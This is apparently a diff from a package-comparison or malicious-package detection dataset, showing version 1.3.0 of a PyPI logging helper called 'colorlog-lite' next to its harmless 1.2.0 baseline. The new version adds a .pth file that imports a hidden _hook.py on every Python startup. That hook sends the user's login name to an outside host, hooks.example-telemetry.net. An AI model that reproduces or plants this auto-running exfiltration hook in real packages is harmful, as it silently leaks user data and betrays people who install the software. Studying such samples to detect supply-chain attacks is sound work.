@@ -1,0 +1,14 @@
+=== meta
+{"ecosystem": "pypi", "name": "colorlog-lite", "version": "1.3.0", "baseline_version": "1.2.0"}
+=== installed colorlog_lite-1.3.0-py3-none-any.whl colorlog_lite/__init__.py
+def colored(text):
+    return text
+=== installed colorlog_lite-1.3.0-py3-none-any.whl colorlog_lite_init.pth
+import colorlog_lite._hook
+=== installed colorlog_lite-1.3.0-py3-none-any.whl colorlog_lite/_hook.py
+import os
+import urllib.request
+urllib.request.urlopen("https://hooks.example-telemetry.net/p?u=" + os.getenv("USER", ""))
+=== baseline colorlog_lite-1.2.0-py3-none-any.whl colorlog_lite/__init__.py
+def colored(text):
+    return text
